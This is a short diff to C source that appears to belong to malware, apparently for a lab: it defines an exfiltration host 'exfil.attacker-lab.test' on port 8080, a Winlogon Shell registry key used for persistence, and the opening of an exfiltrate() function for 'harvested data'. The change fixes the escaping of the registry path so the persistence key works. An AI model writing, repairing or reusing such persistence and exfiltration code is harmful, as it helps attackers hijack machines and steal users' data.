@@ -10,7 +10,7 @@
 #define EXFIL_DOMAIN  "exfil.attacker-lab.test"
 #define EXFIL_PORT    8080
 
-static const char *WINLOGON_KEY = "HKLM\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Shell";
+static const char *WINLOGON_KEY = "HKLM\\Software\\Microsoft\\Windows NT\\CurrentVersion\\Winlogon\\Shell";
 
 /* Send harvested data to exfiltration server */
 void exfiltrate(const char *data, size_t len) {
